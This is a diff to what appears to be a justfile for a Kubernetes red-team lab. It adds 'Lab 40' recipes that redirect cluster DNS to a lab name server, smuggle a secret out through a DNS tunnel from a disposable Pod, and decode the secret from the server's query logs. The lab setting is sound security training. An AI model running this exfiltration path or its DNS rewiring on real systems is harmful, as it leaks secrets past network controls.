@@ -238,6 +238,31 @@ clear-today:
     kubectl -n teller set env deployment/teller-gateway TELLER_RAG_TODAY-
     kubectl -n teller rollout status deployment/teller-gateway --timeout=120s
 
+# Lab 40: point the cluster DNS at the lab name server (the egress path; Lab 69 removes it)
+dns-up:
+    kubectl apply -f redteam/coredns/halcyon-test.yaml
+    kubectl -n kube-system rollout restart deployment/coredns
+    kubectl -n kube-system rollout status deployment/coredns --timeout=120s
+
+# Lab 40: remove the lab DNS forward again
+dns-down:
+    kubectl delete -f redteam/coredns/halcyon-test.yaml --ignore-not-found
+    kubectl -n kube-system rollout restart deployment/coredns
+
+# Lab 40: send a secret out through the raw DNS tunnel, from a throw-away Pod, e.g. just dns-exfil "HSK-7Q2F9C41"
+dns-exfil secret:
+    kubectl -n redteam run dnsexfil --rm -i --restart=Never --image=halcyon/redteam-services:lab-40 \
+      --overrides='{"spec":{"automountServiceAccountToken":false}}' \
+      --command -- python /app/dnsexfil.py "{{secret}}"
+
+# Lab 40: show the names labdns was asked for
+dns-log:
+    kubectl -n redteam logs deploy/labdns --tail 20
+
+# Lab 40: rebuild the smuggled secret from labdns's log
+dns-decode:
+    kubectl -n redteam logs deploy/labdns | uv run python -m redteam.dnsdecode
+
 # Build the red team's lab services image, e.g. just redteam-build lab-34
 redteam-build tag:
     docker build -f redteam/services/Dockerfile -t halcyon/redteam-services:{{tag}} .
